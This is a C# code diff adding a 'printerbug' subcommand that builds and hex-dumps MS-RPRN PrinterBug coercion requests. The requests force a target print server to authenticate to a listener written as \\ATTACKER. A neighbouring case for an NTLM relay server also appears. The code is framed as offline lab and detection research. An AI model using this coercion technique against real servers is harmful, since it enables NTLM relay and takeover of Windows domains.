@@ -1602,6 +1602,34 @@ switch (args[0])
         return 2;
     }
 
+    case "printerbug":
+    {
+        if (args.Length < 3)
+        {
+            Console.Error.WriteLine("usage: printerbug <target> <listener-unc>   e.g. printerbug \\\\DC01 \\\\ATTACKER");
+            Console.Error.WriteLine("  Builds the MS-RPRN PrinterBug coercion requests (OpenPrinter -> RemoteFindFirstPrinterChangeNotificationEx).");
+            return 1;
+        }
+        string target = args[1];      // print server to coerce, e.g. \\DC01
+        string listener = args[2];    // UNC callback the spooler authenticates to, e.g. \\ATTACKER
+        Console.WriteLine("=== MS-RPRN PrinterBug (lab / owner-authorised detection research) ===");
+        Console.WriteLine($"Coerces TARGET {target} to authenticate OUTBOUND to LISTENER {listener} via \\spoolss.");
+        Console.WriteLine("No evasion; request bodies shown for wire study. Lab use only.\n");
+
+        byte[] open = Rprn.BuildOpenPrinter(target);                 // opnum 1, SERVER_READ
+        Console.WriteLine($"-- RpcOpenPrinter (opnum {Rprn.OpnumOpenPrinter}) request body --");
+        Console.Write(Hex.Dump(open));
+
+        // In a live run the 20-byte PRINTER_HANDLE comes from the OpenPrinter response;
+        // a synthetic handle is shown here so the trigger body is inspectable offline.
+        byte[] handle = Convert.FromHexString("000102030405060708090a0b0c0d0e0f10111213");
+        byte[] trigger = Rprn.BuildRemoteFindFirstPrinterChangeNotificationEx(
+            handle, Rprn.PrinterChangeAddJob, listener);            // opnum 65, pOptions=NULL
+        Console.WriteLine($"\n-- RpcRemoteFindFirstPrinterChangeNotificationEx (opnum {Rprn.OpnumRemoteFindFirstPrinterChangeNotificationEx}) request body --");
+        Console.Write(Hex.Dump(trigger));
+        return 0;
+    }
+
     case "ntlmrelayx":
     {
         // ntlmrelayx.py (SMB->SMB relay core): an SMB2 server that relays a victim's NTLM
